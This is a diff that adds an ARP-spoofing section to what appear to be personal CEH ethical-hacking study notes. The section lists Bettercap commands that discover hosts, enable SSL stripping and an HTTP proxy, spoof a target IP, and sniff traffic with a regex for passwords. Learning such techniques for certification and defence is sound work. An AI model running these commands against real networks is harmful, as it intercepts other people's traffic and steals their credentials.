@@ -999,3 +999,29 @@ On the hacker Machine
 ![image](https://github.com/Dlopez86/CEH/assets/145257362/4441d7d4-1313-46b9-ab10-45baeab93654)
 
 
+**ARP Spoofing**
+
+Bettercap:
+
+`bettercap -iface eth0 `
+
+`help`
+
+`net.probe on` (Detect hosts)
+
+`net.recon on` (Read ARP Requests)
+
+`set http.proxy.sslstrip true` (Enable SSLTRIP)
+
+`set arp.spoof.internal true` (Enable spoofing)
+
+`set arp.spoof.targets [IP]` (Setting the IP Target to ARP Spoof)
+
+`http.proxy on` (Initiates http proxy)
+
+`arp.spoof on` (Initiates ARP spoofing)
+
+`net.sniff on` (Performing sniffing)
+
+`set net.sniff.regexp '.password=.+' ` (Regular expression to sniff passwords)
+
